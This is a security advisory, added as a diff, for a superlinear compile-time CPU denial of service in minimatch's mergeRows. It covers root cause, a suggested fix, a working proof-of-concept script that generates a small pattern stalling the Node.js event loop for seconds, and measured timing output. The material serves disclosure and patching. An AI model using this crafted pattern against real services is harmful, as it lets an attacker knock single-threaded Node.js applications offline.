@@ -1,0 +1,152 @@
+minimatch: Superlinear Compile-Time CPU DoS in mergeRows via Repeated #mergeKeys Recomputation
+
+### Summary
+
+Under default options (`optimizationLevel: 1`, `noext: false`), `Minimatch.mergeRows()` recomputes the full prefix/suffix key matrix via `this.#mergeKeys()` inside the per-column loop (`for (let k = 0; k < len; k++)`) on every column `k` that merges even a single pair of rows. This is a residual of `GHSA-cf2h-pxjq-68xw`: a single `6.5 KB` pattern (`M=40, d=8`, within default `MAX_PATTERN_LENGTH = 65,536` and `braceExpandMax = 100,000`) synchronously blocks the Node.js event loop for `3,762.8 ms` (`40.7x` slower than `noext: true`), exceeds `cacheMaxEntryWeight` so every repeated `minimatch()` call pays the full stall again, and scales by `~2x` per `+6` bytes (`d`) and superlinearly in `M`.
+
+### Details
+
+- **Tested version & commit**: `v11.0.23` (`main` commit `678d0729db75fa603e4b59f804aa92dcc48210b8`)
+- **Installation method**: Upstream source clone tested with `tsx` on Node.js `v20.16.0` (runtime dependencies installed via `npm install --omit=dev --ignore-scripts`)
+- **Deployment context**: Library (`minimatch`); affects any Node.js process compiling untrusted glob patterns via `minimatch()`, `minimatch.filter()`, or `new Minimatch()`
+- **Authentication mode & relevant config (secrets redacted)**: N/A (in-process glob-matching library)
+- **Default settings vs. opt-in features**: Affects **default settings** (`optimizationLevel: 1`, `noext: false`, `braceExpandMax: 100_000`, `MAX_PATTERN_LENGTH: 65_536`); requires no non-default options
+- **Affected files & symbols**:
+  - `src/index.ts` — `Minimatch.mergeRows()` (lines `1134–1190`, specifically line `1186`)
+  - `src/index.ts` — `Minimatch.#mergeKeys()` (lines `1197–1239`)
+
+Vulnerable snippet (`src/index.ts:1161-1188`):
+```ts
+        const drop = new Set<number>()
+        for (const g of groups.values()) {
+          if (g.length < 2) continue
+          const [first, ...rest] = g as [number, ...number[]]
+          const alts = g.map(i => this.globParts[i]![k]!)
+          const glob = `@(${alts.join('|')})`
+          if (glob.length > MAX_PATTERN_LENGTH || extglobCount(glob) > MAX_EXTGLOBS) continue
+          this.globParts[first]![k] = glob
+          this.set[first]![k] = this.parse(glob) as Matcher
+          for (const i of rest) drop.add(i)
+        }
+        if (drop.size) {
+          merged = true
+          this.set = this.set.filter((_, i) => !drop.has(i))
+          this.globParts = this.globParts.filter((_, i) => !drop.has(i))
+          if (this.set.length < 2) return
+          keys = this.#mergeKeys()
+        }
+```
+
+*(Comments on lines `1166–1168` and `1183` omitted and `if (...)` wrapped onto one line to fit `<= 20` lines while preserving identical tokens from `v11.0.23`.)*
+
+**Root cause**: Although `GHSA-cf2h-pxjq-68xw` replaced quadratic row joining with linear-time `#mergeKeys()`, `mergeRows()` still calls `this.#mergeKeys()` inside the `for (let k = 0; k < len; k++)` loop whenever `drop.size > 0` at column `k`. The existing `MAX_PATTERN_LENGTH` and `MAX_EXTGLOBS` checks guard only a single merged portion string, not the number of full-matrix `#mergeKeys()` recomputations. With `M` disjoint pairs across `2^d` unmergeable literal branches, total compile work is `O(M * R * L)` instead of `O(R * L)`.
+
+**Suggested fix**: Move `drop` and the `this.set` / `this.globParts` filtering (and `#mergeKeys()` call) outside the `for (let k = 0; k < len; k++)` loop, tracking a `dirty` set of rows already modified or dropped during the current pass so untouched rows keep exact `pre`/`suf` keys. All disjoint pairs then merge in a single `#mergeKeys()` pass (and the outer `while (merged)` loop handles follow-up merges). See `scan-verify/minimatch/poc/03-merge-rows-recompute-keys.patch` — passes `git apply --check`, preserves identical `finalRows` (`10,240`), passes 3-way/cascaded/over-length edge-case assertions, and reduces `M=40, d=8` compile time from `3,762.8 ms` to `372.4 ms` (`10.1x` faster). Additionally consider a work budget on total `#mergeKeys()` iterations in `while (merged)` to bound any crafted cascaded chain that forces one merge per pass.
+
+### Proof of concept
+
+**Setup**:
+```bash
+# Requires Node.js 20+, tsx on PATH (or TSX_BIN), and upstream minimatch v11.0.23
+# source with runtime deps installed (npm install --omit=dev --ignore-scripts).
+MINIMATCH_REPO="./minimatch"
+```
+
+**Reproduction / Exploit**:
+```bash
+#!/usr/bin/env sh
+set -eu
+
+REPO_DIR="${MINIMATCH_REPO:-.}"
+TSX_BIN="${TSX_BIN:-tsx}"
+TMP_DIR="$(mktemp -d)"
+trap 'rm -rf "$TMP_DIR"' EXIT
+SCRIPT="$TMP_DIR/check.mts"
+
+cat >"$SCRIPT" <<'EOF'
+import path from 'node:path'
+import { pathToFileURL } from 'node:url'
+
+const repo = path.resolve(process.argv[2] ?? '.')
+const { minimatch, Minimatch } = await import(
+  pathToFileURL(path.join(repo, 'src/index.ts')).href
+)
+
+// Build a compact pattern with M disjoint wildcard-differing pairs across
+// 2^d unmergeable literal suffix copies. Under default options, mergeRows()
+// recomputes #mergeKeys() across the entire remaining row matrix on every
+// column k = 0..M-1 that merges even a single pair.
+const buildPattern = (M: number, d: number) => {
+  const alts: string[] = []
+  for (let j = 0; j < M; j++) {
+    const a = Array(M).fill('0')
+    a[j] = 'a*'
+    const b = Array(M).fill('0')
+    b[j] = 'b*'
+    alts.push(a.join('/'), b.join('/'))
+  }
+  return '{' + alts.join(',') + '}' + '/{0,1}'.repeat(d)
+}
+
+const measure = (M: number, d: number, opts?: { noext?: boolean }) => {
+  const pat = buildPattern(M, d)
+  const t0 = performance.now()
+  const mm = new Minimatch(pat, opts)
+  const ms = performance.now() - t0
+  return { len: pat.length, rows: mm.globSet.length, finalRows: mm.set.length, ms }
+}
+
+// Warm up JIT
+measure(4, 2)
+measure(4, 2, { noext: true })
+
+// 1. Exponential row growth via +6 bytes ('/{0,1}') per step of d at M=40
+for (const d of [6, 7, 8] as const) {
+  const ctrl = measure(40, d, { noext: true })
+  const exp = measure(40, d)
+  console.log(`[CONTROL] noext=true M=40 d=${d} len=${ctrl.len}B rows=${ctrl.rows} final=${ctrl.finalRows} time=${ctrl.ms.toFixed(1)}ms`)
+  console.log(`[EXPLOIT] default    M=40 d=${d} len=${exp.len}B rows=${exp.rows} final=${exp.finalRows} time=${exp.ms.toFixed(1)}ms (${(exp.ms / Math.max(ctrl.ms, 0.1)).toFixed(1)}x slower)`)
+}
+
+// 2. Superlinear M scaling at fixed d=4 (extra O(M) factor from #mergeKeys() loop)
+for (const M of [20, 40, 60] as const) {
+  const ctrl = measure(M, 4, { noext: true })
+  const exp = measure(M, 4)
+  console.log(`[CONTROL] noext=true M=${M} d=4 len=${ctrl.len}B rows=${ctrl.rows} time=${ctrl.ms.toFixed(1)}ms`)
+  console.log(`[EXPLOIT] default    M=${M} d=4 len=${exp.len}B rows=${exp.rows} time=${exp.ms.toFixed(1)}ms (${(exp.ms / Math.max(ctrl.ms, 0.1)).toFixed(1)}x slower)`)
+}
+
+// 3. Repeated top-level minimatch() calls are NOT cached (exceeds cacheMaxEntryWeight)
+const p7 = buildPattern(40, 7)
+const c1Start = performance.now()
+minimatch('x', p7)
+const c1 = performance.now() - c1Start
+const c2Start = performance.now()
+minimatch('x', p7)
+const c2 = performance.now() - c2Start
+console.log(`[EXPLOIT] repeated minimatch('x', p7) call1=${c1.toFixed(1)}ms call2=${c2.toFixed(1)}ms (uncached)`)
+EOF
+
+"$TSX_BIN" "$SCRIPT" "$REPO_DIR"
+```
+
+**Observed output**:
+```text
+[CONTROL] noext=true M=40 d=6 len=6517B rows=5120 final=5120 time=55.0ms
+[EXPLOIT] default    M=40 d=6 len=6517B rows=5120 final=2560 time=675.3ms (12.3x slower)
+[CONTROL] noext=true M=40 d=7 len=6523B rows=10240 final=10240 time=51.6ms
+[EXPLOIT] default    M=40 d=7 len=6523B rows=10240 final=5120 time=1481.0ms (28.7x slower)
+[CONTROL] noext=true M=40 d=8 len=6529B rows=20480 final=20480 time=92.5ms
+[EXPLOIT] default    M=40 d=8 len=6529B rows=20480 final=10240 time=3762.8ms (40.7x slower)
+[CONTROL] noext=true M=20 d=4 len=1665B rows=640 time=1.9ms
+[EXPLOIT] default    M=20 d=4 len=1665B rows=640 time=17.3ms (9.3x slower)
+[CONTROL] noext=true M=40 d=4 len=6505B rows=1280 time=3.7ms
+[EXPLOIT] default    M=40 d=4 len=6505B rows=1280 time=104.9ms (28.4x slower)
+[CONTROL] noext=true M=60 d=4 len=14545B rows=1920 time=11.7ms
+[EXPLOIT] default    M=60 d=4 len=14545B rows=1920 time=396.0ms (33.9x slower)
+[EXPLOIT] repeated minimatch('x', p7) call1=1369.8ms call2=1336.0ms (uncached)
+```
+
+### Impact
+
+A single `6.5 KB` pattern compiled with default options (`optimizationLevel: 1`, `noext: false`) synchronously blocks the Node.js event loop for **`3.76 s`** at `M=40, d=8` (`20,480` expanded rows, `40.7x` slower than `noext: true`). Because the expanded weight exceeds `cacheMaxEntryWeight = 4,096`, the compiled matcher is **not cached**, so repeated top-level `minimatch()` calls pay the full stall every time (`call1=1369.8ms`, `call2=1336.0ms` for `M=40, d=7`). Adding `/{0,1}` (`+6` bytes per increment of `d`) doubles both row count and compile time while staying below `braceExpandMax = 100,000` (e.g., `d=10` is `6,541` bytes / `81,920` rows, projecting to `~15 s` on the same hardware; `M=80, d=9` is `~25 KB` / `81,920` rows and scales superlinearly with `M`). A small number of such patterns can stall a single-threaded Node.js service.
